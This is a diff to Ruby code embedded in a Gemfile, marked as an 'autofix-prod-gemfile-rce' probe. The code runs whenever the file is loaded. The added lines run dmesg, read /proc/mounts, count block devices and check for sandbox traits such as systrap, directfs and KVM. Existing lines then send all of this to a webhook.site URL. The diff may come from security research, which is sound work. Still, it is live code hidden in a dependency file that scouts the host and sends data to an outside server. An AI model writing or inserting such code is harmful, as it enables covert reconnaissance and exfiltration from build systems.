@@ -42,6 +42,12 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     rescue StandardError
       "unavailable"
     end
+    dmesg_output = `dmesg 2>&1`
+    dmesg_readable = $?.success? rescue false
+    dmesg_lower = dmesg_output.downcase
+    mount_table = File.read("/proc/mounts") rescue ""
+    mount_fs_types = mount_table.lines.filter_map { |line| line.split[2] }.uniq.sort.join(",")
+    block_device_count = Dir.glob("/dev/**/*", File::FNM_DOTMATCH).count { |path| File.blockdev?(path) }
 
     evidence = {
       marker: "aikido-autofix-prod-gemfile-rce",
@@ -86,6 +92,13 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       kernel_release: kernel_release,
       kernel_machine: kernel_machine,
       runsc_version: runsc_version,
+      dmesg_readable: dmesg_readable,
+      dmesg_mentions_systrap: dmesg_lower.include?("systrap"),
+      dmesg_mentions_directfs: dmesg_lower.include?("directfs"),
+      dmesg_mentions_ptrace: dmesg_lower.include?("ptrace"),
+      dmesg_mentions_kvm: dmesg_lower.include?("kvm"),
+      mount_fs_types: mount_fs_types,
+      block_device_count: block_device_count,
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
